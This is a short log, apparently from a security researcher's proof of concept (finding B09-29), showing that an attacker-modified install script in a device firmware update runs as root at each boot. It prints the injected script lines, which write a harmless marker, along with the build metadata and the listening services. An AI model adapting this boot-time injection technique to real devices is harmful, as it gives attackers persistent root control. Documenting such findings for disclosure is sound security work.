@@ -1,0 +1,22 @@
+@@ === boot 2 of the updated eMMC: vendor rc.params ran the attacker-modified /tmp/fs/install ===
+-rw-r--r--    1 root     root            33 Jan  1  1970 [0;0m/tmp/disk/ATTACKER_MARKER[0m
+@@ ATTACKER_MARKER content: uid=0 origin=attacker-fs-install
+@@ checked at guest uptime 51s (the VM has no RTC, so file times are not usable)
+#!/bin/sh
+
+# >>> B09-29 PoC: added by the attacker; runs as root at every boot via /etc/init.d/rc.params
+echo "uid=$(id -u) origin=attacker-fs-install" > /tmp/disk/ATTACKER_MARKER
+# <<<
+68f622ef298dfaa017f22e0537263a2f  /tmp/fs/install
+BOARD_NAME=smg500
+SOFTTYPE=sip
+BUILD=3.20.5.4900
+TIMESTAMP=2023-03-03 16:44:38
+
+PATCHED_BY=attacker-B09-29-PoC
+@@ vendor services after the update:
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      
+tcp        0      0 :::80                   :::*                    LISTEN      
+tcp        0      0 :::22                   :::*                    LISTEN      
+tcp        0      0 :::443                  :::*                    LISTEN      
+@@ === done ===
